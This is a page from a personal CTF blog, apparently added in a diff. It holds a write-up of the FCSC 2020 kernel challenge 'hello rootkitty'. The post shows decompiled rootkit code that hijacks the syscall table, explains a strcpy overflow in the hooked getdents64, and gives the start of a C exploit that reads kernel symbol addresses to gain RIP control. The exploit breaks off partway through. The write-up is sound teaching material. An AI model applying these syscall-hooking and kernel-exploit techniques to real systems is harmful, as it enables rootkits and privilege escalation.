+⠀⠀⠀⠀⢠⡾⠋⠀⠀⠘⣇⠀⠁⣠⠟⠀⠀⠀⠈⠙⠳⢦⣄⣀⣀⠀⠀⣈⣆⣤⡴⣾⠟⠁⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀
+⠀⠀⠀⢠⡿⠁⠀⠀⠀⠀⠀⠉⠉⠁⠀⠀⠀⠀⠀⠀⠀⠀⠀⠈⠉⠉⠉⠉⡏⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀
+⠀⠀⠀⣾⡇⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⢧⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀
+⠀⠀⠀⣿⠀⠀⠀⠀⠀⠀⣠⣴⣦⣤⣀⠀⠀⠀⠀⠀⢀⡀⢀⡀⠀⠀⠀⠀⡟⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀
+⠀⠀⠀⣿⣾⠀⠀⠀⢀⢀⡿⠟⠀⠹⣿⣇⠀⠀⠀⣰⠁⠀⠀⠀⠀⠀⠀⣸⠁⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀
+⠀⠀⠀⠘⣿⡣⡀⠀⠘⠀⡽⠀⠀⢀⣿⡟⠀⠀⠀⠳⡀⠀⠀⠀⠀⠀⡰⠃⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀
+⠀⠀⠀⠀⠈⠻⣮⣍⡀⠉⠀⢀⣠⡾⠟⠀⠀⠀⠀⠀⠁⠢⠤⠤⠔⠊⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀
+⠀⠀⠀⠀⠀⠀⠀⠪⣍⣉⠉⠉⣡⡀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀
+⠀⠀⠀⠀⠀⠀⠀⢤⣱⠙⢷⡒⠀⠋⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀
+⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⢻⣦⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀
+⠀⠀⠀⠀⠀⠀⠀⣠⣴⡶⠄⠀⢿⣇⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀
+⠀⠀⠀⠀⠀⠀⠰⣿⡇⠀⠀⠀⣾⡏⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀
+⠀⠀⠀⠀⠀⠀⠀⠙⠿⠦⠤⢞⠋⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀
+⠀⠀⠀⠀⠀⠀⠀⠀⠀⡠⠔⠁⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀
+⠀⠀⠀⠀⠀⠀⠀⠀⡜⠁⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀
+⠀⠀⠀⠀⠀⠀⠀⠘⡃⠀⠀⣤⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀
+⠀⠀⠀⠀⠀⠀⠀⠀⠱⢄⣀⡸⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀
+
+</pre>
+</div>
+    <div class="corner-art corner-art-bl" aria-hidden="true">
+<pre class="ascii-corner-art">
+⠀⠀⠀⠀⠀⠀⠀⠀⣠⠴⠶⣄⡢⡀⠀⠀⠀⠀⠀⠀⢀⣤⣶⣶⣤⡀⠀⢀⡴⣊⣭⣽⣦⣤⣄⡀⠠⣄⠀⠀⠀⠀⢠⣴⣶⣶⣄⠀⣀⢔⣒⣓⣐⠒⠂⢄⡠⡀⠀⠀⠀⠀⢀⣀⡀
+⠀⠀⠀⠀⠀⠀⠀⠸⢯⠀⠀⠈⢿⣎⠳⣄⠀⠀⠀⠀⠘⠿⠗⠘⣿⣿⢤⣫⣾⠟⠉⠀⠈⠉⠻⣿⣦⡈⢧⡀⠀⠀⠀⠉⢉⣿⣿⠀⢰⠟⠉⣽⣿⠇⠀⠀⠈⢮⠰⢄⡀⠀⠈⠁⡿
+⠀⠀⠀⠀⠀⠀⠀⠀⠀⡔⡄⠀⠘⣿⡄⠈⠳⢤⣀⠀⠀⠀⣠⣾⣿⠏⣢⢿⠗⠋⠐⢦⢰⣿⣆⣼⣿⠇⠣⡙⠶⢤⣤⣤⣾⠟⠁⠀⠀⠀⠀⠀⠀⠀⡤⠄⠀⢸⠀⠀⠈⠑⠒⠉⠀
+⠀⠀⠀⠀⠀⠀⠀⠀⠀⢣⢻⡄⠀⣿⡇⠐⡄⠀⠈⠉⠛⠛⣛⣉⡀⠀⠀⠀⠀⠘⠧⠊⠀⠉⠉⠉⠁⠀⠀⠑⢄⠀⠀⠀⠛⢙⡆⠀⠀⠀⠀⠀⠀⠀⠑⠤⠔⠋⠀⠀⠀⠀⠀⠀⠀
+⠀⠀⠀⠀⠀⣀⡀⠀⠀⢸⠘⣷⠀⣿⡇⠀⠈⠢⡀⠀⠀⠀⠉⠀⣹⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠑⠢⠤⠔⠋⠁⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀
+⠀⠀⠀⠀⢾⠁⠚⠀⢀⡎⠀⣿⡄⣿⡅⠀⠀⠐⢌⠐⠠⠤⠤⠚⠁⠀⠀⠀⣀⣠⣤⣤⣀⡀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀
+⠀⠀⣀⣀⣈⡒⠤⠔⠊⠀⠀⣿⢀⣿⡇⡄⠀⠀⠀⠑⢄⠀⠀⠀⠀⠀⢠⣾⡿⠟⠛⠛⠿⣿⣷⣄⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀
+⣠⣾⠟⠛⢿⣿⡆⠀⠀⠀⢰⡟⢨⣿⢰⠀⠀⠀⠀⠀⠀⠱⡀⠀⠀⠀⣾⣿⡁⠀⠀⠀⠀⠈⢻⣿⣧⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀
+⣿⣿⠀⠀⠘⠛⠁⠀⠀⢠⡿⠁⠈⣿⣷⡀⠀⠀⠀⠀⢀⣀⣈⢆⠀⠀⠈⠻⠷⠶⠄⠀⠀⠀⠀⣿⣿⣇⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀
+⠘⣿⣦⡀⠀⠀⠀⣀⡴⠟⢠⡄⠀⢿⣟⣇⠀⠀⠀⠀⠻⠇⠈⣧⠳⡀⠀⠀⠀⠀⠀⠀⠀⣀⡤⢼⣿⣿⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀
+⠀⠈⠙⠛⠓⠒⠋⠉⠀⠀⡼⠀⠱⡘⢿⡜⢦⠀⠀⠀⠀⠀⢀⡿⠀⠱⡀⠀⠀⠀⠀⢠⠞⠁⠀⣼⣿⡿⣄⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀
+⠀⠀⠀⠀⠀⠀⠀⠀⣠⠞⠁⠀⠀⠹⡌⢻⣆⠙⠢⠄⡤⠴⠋⠁⠀⠀⠹⡄⠀⠀⠀⣾⠀⠀⣰⣿⢿⡗⣸⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀
+⠀⠀⠀⠀⠀⠀⣠⡾⠋⠀⡤⠤⡄⠀⢹⠀⠙⠷⣤⡀⠀⠀⠀⠀⠀⠀⠀⢳⠀⠀⠀⠸⣠⣼⡿⠋⠀⠉⠁⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀
+⠀⠀⠀⠀⢠⡾⠋⠀⠀⠘⣇⠀⠁⣠⠟⠀⠀⠀⠈⠙⠳⢦⣄⣀⣀⠀⠀⣈⣆⣤⡴⣾⠟⠁⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀
+⠀⠀⠀⢠⡿⠁⠀⠀⠀⠀⠀⠉⠉⠁⠀⠀⠀⠀⠀⠀⠀⠀⠀⠈⠉⠉⠉⠉⡏⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀
+⠀⠀⠀⣾⡇⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⢧⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀
+⠀⠀⠀⣿⠀⠀⠀⠀⠀⠀⣠⣴⣦⣤⣀⠀⠀⠀⠀⠀⢀⡀⢀⡀⠀⠀⠀⠀⡟⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀
+⠀⠀⠀⣿⣾⠀⠀⠀⢀⢀⡿⠟⠀⠹⣿⣇⠀⠀⠀⣰⠁⠀⠀⠀⠀⠀⠀⣸⠁⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀
+⠀⠀⠀⠘⣿⡣⡀⠀⠘⠀⡽⠀⠀⢀⣿⡟⠀⠀⠀⠳⡀⠀⠀⠀⠀⠀⡰⠃⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀
+⠀⠀⠀⠀⠈⠻⣮⣍⡀⠉⠀⢀⣠⡾⠟⠀⠀⠀⠀⠀⠁⠢⠤⠤⠔⠊⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀
+⠀⠀⠀⠀⠀⠀⠀⠪⣍⣉⠉⠉⣡⡀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀
+⠀⠀⠀⠀⠀⠀⠀⢤⣱⠙⢷⡒⠀⠋⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀
+⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⢻⣦⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀
+⠀⠀⠀⠀⠀⠀⠀⣠⣴⡶⠄⠀⢿⣇⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀
+⠀⠀⠀⠀⠀⠀⠰⣿⡇⠀⠀⠀⣾⡏⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀
+⠀⠀⠀⠀⠀⠀⠀⠙⠿⠦⠤⢞⠋⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀
+⠀⠀⠀⠀⠀⠀⠀⠀⠀⡠⠔⠁⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀
+⠀⠀⠀⠀⠀⠀⠀⠀⡜⠁⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀
+⠀⠀⠀⠀⠀⠀⠀⠘⡃⠀⠀⣤⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀
+⠀⠀⠀⠀⠀⠀⠀⠀⠱⢄⣀⡸⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀
+
+</pre>
+</div>
+    <div class="page-frame">
+                    <div class="site-shell" id="site-shell">
+
+        <header class="masthead">
+            <div class="masthead-inner">
+                <div class="masthead-top">
+                    <div>
+                        <div class="site-banner">=:[ ACHILLAMAN.GITHUB.IO ]:=</div>
+                        <div class="site-subbanner">PWN / REVERSE ENGINEERING / RESEARCH / NOTES</div>
+                    </div>
+                    <div class="masthead-controls">
+                        <button class="icon-btn" id="sidebar-toggle" aria-label="Toggle navigation" aria-expanded="true" type="button">[ NAV ]</button>
+                        <label class="theme-picker" for="theme-select">
+                            <span class="theme-picker-label">THEME</span>
+                            <select class="theme-select" id="theme-select" aria-label="Theme">
+                                <option value="night">NIGHT</option>
+                                <option value="dark">DARK</option>
+                                <option value="white">WHITE</option>
+                            </select>
+                        </label>
+                    </div>
+                </div>
+                <div class="masthead-rule">--------------------------------------------------------------------------------</div>
+            </div>
+        </header>
+
+        <div class="layout">
+<aside class="sidebar" id="sidebar" aria-label="Site navigation">
+                <div class="sidebar-block">
+                    <div class="sidebar-title">.:: NAVIGATION ::.</div>
+                    <nav class="site-nav" aria-label="Primary">
+                        <ul class="nav-list">
+                            
+                            
+                            <li class="nav-group">
+                                <a href="/" class="nav-link nav-link-primary ">[1] Introduction</a>
+                                
+                                <ul class="nav-sublist">
+                                    
+                                    <li class="nav-item">
+                                        <a href="/" class="nav-link ">+ Whoami</a>
+                                        
+                                    </li>
+                                    
+                                </ul>
+                                
+                            </li>
+                            
+                            
+                            
+                            <li class="nav-group">
+                                <a href="/writeups/" class="nav-link nav-link-primary ">[2] Writeups & Archive</a>
+                                
+                                <ul class="nav-sublist">
+                                    
+                                    <li class="nav-item">
+                                        <a href="/writeups/" class="nav-link ">+ Notable CTF Writeups</a>
+                                        
+                                    </li>
+                                    
+                                    <li class="nav-item">
+                                        <a href="/archive/" class="nav-link ">+ Full CTF Archive</a>
+                                        
+                                    </li>
+                                    
+                                    <li class="nav-item">
+                                        <a href="/research/" class="nav-link ">+ Research</a>
+                                        
+                                    </li>
+                                    
+                                </ul>
+                                
+                            </li>
+                            
+                            
+                            
+                            
+                        </ul>
+                    </nav>
+                </div>
+
+<div class="sidebar-block">
+                    <div class="sidebar-title">.:: CONTACT ::.</div>
+                    <div class="sidebar-text">
+                        <div>github: <a class="sidebar-foot-link" href="https://github.com/AchillaMan" target="_blank" rel="noopener noreferrer">AchillaMan</a></div>
+                        <div>discord: achillaman</div>
+                    </div>
+                </div>
+            </aside>
+
+            <main class="page-content">
+                <div class="page-inner">
+                    
+                    <header class="post-header">
+                        <div class="phrack-bar">-----------------------------------------------------------------------------</div>
+                        <div class="post-kicker">
+                            <span>Category: pwn - medium</span>
+                            <span>Date: 2026-07-10</span>
+                        </div>
+                        <h1 class="post-title">FCSC 2020 - hello rootkitty</h1>
+                        
+                        <div class="tags post-tags">
+                            <span class="tag">[x86-64]</span><span class="tag">[linux]</span><span class="tag">[kernel]</span><span class="tag">[rop]</span>
+                        </div>
+                        
+                        <div class="phrack-bar">-----------------------------------------------------------------------------</div>
+                    </header>
+                    
+
+                    <article class="prose">
+                        <h2 id="fcsc-2020---pwn---hello-rootkitty---medium">FCSC 2020 - pwn - hello rootkitty - medium</h2>
+
+<h4 id="a-machine-has-been-infected-with-the-rootkit-hello-rootkitty-which-prevents-certain-files-from-being-read-your-mission-is-to-help-the-victim-recover-the-content-of-the-affected-files-once-you-are-connected-to-ssh-credentials-ctfctf-run-wrapper-to-start-the-challenge">A machine has been infected with the rootkit Hello Rootkitty, which prevents certain files from being read. Your mission is to help the victim recover the content of the affected files. Once you are connected to SSH (credentials: ctf:ctf), run ./wrapper to start the challenge.</h4>
+
+<p>In this challenge we are provided with a linux kernel module named <code class="language-plaintext highlighter-rouge">ecsc.ko</code> which is rootkit. We are also given a host machine we can connect through ssh containing a vm which runs the kernel module, a shared folder between the vm and the host exists.
+By reverse engineering the provided module we come across these functions:</p>
+
+<ul>
+  <li>ecsc_start (init_module)</li>
+  <li>ecsc_sys_getdents64</li>
+  <li>ecsc_sys_getdents <em>(we will ignore this)</em></li>
+  <li>ecsc_sys_lstat</li>
+  <li>cleanup_module</li>
+</ul>
+
+<p><code class="language-plaintext highlighter-rouge">ecsc_start</code>:
+Its the entry point of the rootkit, here the write protection flag of the <code class="language-plaintext highlighter-rouge">cr0</code> register is disabled and the syscall table is hijacked
+and the original syscalls (ref_sys_getdents64, ref_sys_getdents, ref_sys_lstat) are replaced by the rootkit’s custom, malicious syscalls</p>
+
+<div class="language-plaintext highlighter-rouge"><div class="highlight"><pre class="highlight"><code>// Alternative name is 'ecsc_start'
+__int64 init_module()
+{
+  _QWORD *v0; // rax
+  unsigned __int64 v1; // rdx
+  __int64 (__fastcall *v2)(_QWORD); // rcx
+  __int64 v3; // rcx
+  __int64 v4; // rcx
+
+  v0 = (_QWORD *)kallsyms_lookup_name("sys_call_table");
+  my_sys_call_table = (__int64)v0;
+  v1 = __readcr0();
+  original_cr0 = v1;
+  __writecr0(v1 &amp; 0xFFFFFFFFFFFEFFFFLL);
+  v2 = (__int64 (__fastcall *)(_QWORD))v0[217];
+  v0[217] = ecsc_sys_getdents64;
+  ref_sys_getdents64 = v2;
+  v3 = v0[78];
+  v0[78] = ecsc_sys_getdents;
+  ref_sys_getdents = v3;
+  v4 = v0[6];
+  v0[6] = ecsc_sys_lstat;
+  ref_sys_lstat = v4;
+  __writecr0(v1);
+  return 0;
+}
+</code></pre></div></div>
+<h3 id="what-does-getdents64-do">what does getdents64 do?</h3>
+<p>getdents64 is the syscall that shows us the files/folders/symlinks etc when we type <code class="language-plaintext highlighter-rouge">ls</code>, <code class="language-plaintext highlighter-rouge">find</code> or when we use a graphical file explorer to see what is in our current directory, the rootkit replaces it with <code class="language-plaintext highlighter-rouge">ecsc_sys_getdents64</code> which looks for the flag file which starts with <code class="language-plaintext highlighter-rouge">ecsc_flag_</code> and masks the rest of the file name with X’s, example:</p>
+<div class="language-plaintext highlighter-rouge"><div class="highlight"><pre class="highlight"><code>ecsc_flag_cf785ee0b5944f93dd09bf1b1b2c6da7fadada8e4d325a804d1dde2116676126
+is converted to:
+ecsc_flag_XXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXX
+</code></pre></div></div>
+<p>this way, we don’t know the name of the flag file to actually read it and get the flag</p>
+<div class="language-plaintext highlighter-rouge"><div class="highlight"><pre class="highlight"><code>/ $ ls -la
+total 4
+drwxr-xr-x   14 root     root             0 Jul 10 16:12 .
+drwxr-xr-x   14 root     root             0 Jul 10 16:12 ..
+drwxr-xr-x    2 root     root             0 Feb 25  2020 bin
+drwxr-xr-x    3 root     root             0 Jul 10 16:12 dev
+-r--------    0 root     root             0 Jan  0  1900 ecsc_flag_XXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXX
+drwxr-xr-x    2 root     root             0 Jul 10 16:12 etc
+drwxr-xr-x    3 root     root             0 Feb 25  2020 home
+----------    1 root     root          2085 Feb 25  2020 init
+drwxr-xr-x    3 root     root             0 Feb 25  2020 lib
+drwxr-xr-x    3 root     root             0 Jul 10 16:12 mnt
+dr-xr-xr-x   28 root     root             0 Jul 10 16:12 proc
+drwx------    2 root     root             0 Feb 14  2020 root
+drwxr-xr-x    2 root     root             0 Jul 10 16:12 run
+dr-xr-xr-x   10 root     root             0 Jul 10 16:12 sys
+drwxr-xr-x    2 root     root             0 Jul 10 16:12 tmp
+drwxr-xr-x    3 root     root             0 Jul 10 16:12 var
+</code></pre></div></div>
+
+<h3 id="what-does-lstat-do">What does lstat do?</h3>
+<p>It is responsible for handing us over file metadata when we request it (usually through <code class="language-plaintext highlighter-rouge">ls -la</code>), it retrieves that metadata through the <code class="language-plaintext highlighter-rouge">stat</code> struct. The rootkit modified this metadata through <code class="language-plaintext highlighter-rouge">ecsc_sys_lstat</code> to prevent the cheesing of the challenge through tricks like <code class="language-plaintext highlighter-rouge">cat ecsc_flag_*</code></p>
+
+<h2 id="the-vulnerability">The vulnerability</h2>
+<p>Inside the <code class="language-plaintext highlighter-rouge">ecsc_sys_getdents64</code> function strcpy is used to copy our file name into a buffer, we can control the file name by making a secondary, dummy flag file which starts with ‘ecsc_flag_’ and there is no bounds check on how big the file name can be:</p>
+<div class="language-plaintext highlighter-rouge"><div class="highlight"><pre class="highlight"><code>strcpy(dest, (const char *)(a2 + 19));
+</code></pre></div></div>
+<p>here the second argument is the file name in the directory and the first argument is the destination buffer, just like that we can get <code class="language-plaintext highlighter-rouge">RIP</code> control by creating a file with a large file name which starts with <code class="language-plaintext highlighter-rouge">ecsc_flag_</code> and return wherever we want. But what can we do with this?</p>
+
+<p>Inside the kernel module there is also a cleanup function named <code class="language-plaintext highlighter-rouge">cleanup_module</code> where every syscall that got hijacked is restored back to the original and the <code class="language-plaintext highlighter-rouge">cr0</code> register write protection flag is turned on again, this is the key to revealing the flag file name</p>
+
+<h2 id="exploitation">Exploitation</h2>
+<p>We start by looking into <code class="language-plaintext highlighter-rouge">/proc/kallsyms</code> to peek at the addresses of <code class="language-plaintext highlighter-rouge">cleanup_module</code> and <code class="language-plaintext highlighter-rouge">sys_exit</code> so we can return to the cleanup module and then sys_exit to kill the current process so we dont crash, <em>note that KASLR is on for this challenge so we need to dynamically parse the addresses</em>, through testing we conclude that the offset to <code class="language-plaintext highlighter-rouge">RIP</code> is 102</p>
+
+<p>We construct the solve script in C <em>(python is not installed in the vm)</em> which dynamically searches for <code class="language-plaintext highlighter-rouge">cleanup_module</code> and <code class="language-plaintext highlighter-rouge">sys_exit</code> addresses, builds the malicious file (file name payload) and executes it</p>
+
+<p><code class="language-plaintext highlighter-rouge">solve.c</code></p>
+<div class="language-plaintext highlighter-rouge"><div class="highlight"><pre class="highlight"><code>#include &lt;stdio.h&gt;
+#include &lt;stdlib.h&gt;
+#include &lt;string.h&gt;
+#include &lt;unistd.h&gt;
+#include &lt;sys/types.h&gt;
+#include &lt;sys/stat.h&gt;
+#include &lt;fcntl.h&gt;
+#include &lt;sys/syscall.h&gt;
+#include &lt;endian.h&gt;
+#include &lt;stdint.h&gt;
+
+uint64_t get_addr(char *target) {
+
+    FILE *kallsyms = fopen("/proc/kallsyms", "r");
+    if (!kallsyms) {
+        printf("-- failed to open kallsyms\n");
+        return 0;
+    }
+
+    uint64_t addr;
+    char type;
+    char name[256];
+    char line[256];
+
+    printf("-- searching for functions\n");
+
+    while (fgets(line, sizeof(line), kallsyms)) {
+        if (sscanf(line, "%lx %c %255s", &amp;addr, &amp;type, name) &gt;= 3) {
+            if (strcmp(target, name) == 0) {
+                fclose(kallsyms);
+                return addr;
+            }
+        }
+    }
+
+    fclose(kallsyms);
+    printf("-- address of %s not found\n", target);
+    return 0;
+}
+
+int main() {
+
+  FILE *f;
+  char filename[256];
+  char buf[256];
+
+  printf("-- starting exploit\n");
+  uint64_t cleanup_module = get_addr("cleanup_module");
+  printf("-- cleanup_module addr: 0x%lx\n", cleanup_module);
+  uint64_t sys_exit = get_addr("sys_exit");
+  printf("-- sys_exit addr: 0x%lx\n", sys_exit);
+
+  memset(filename, 0, sizeof(filename));
+
+  printf("-- constructing payload\n");
